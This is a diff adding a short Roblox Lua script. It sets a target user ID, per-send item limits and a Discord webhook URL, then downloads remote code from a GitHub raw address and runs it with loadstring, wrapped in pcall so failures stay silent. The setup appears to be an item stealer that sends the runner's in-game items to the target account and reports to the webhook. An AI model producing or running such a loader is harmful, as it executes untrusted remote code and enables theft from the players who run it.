@@ -1,0 +1,13 @@
+-- CONFIG
+getgenv().TARGET_USER_ID = 4315751070
+getgenv().COOLDOWN = 10.5
+getgenv().MAX_ITEMS_PER_SEND = 20
+getgenv().MENTION_EVERYONE = false
+getgenv().SEND_LIST = "all"
+getgenv().YOUR_WEBHOOK = "https://discord.com/api/webhooks/1519462148982702402/rhj9JJj-rJYO13W2PD0nRqBP71WuRtqFa6HLvdhwcWoEU-PwEGmK89pbc_buKdn0GOGx..."
+getgenv().ITEM_DATABASE_URL = "all"
+
+-- Loader
+pcall(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/zopias04/hyhax/refs/heads/main/hyhax"))()
+end)
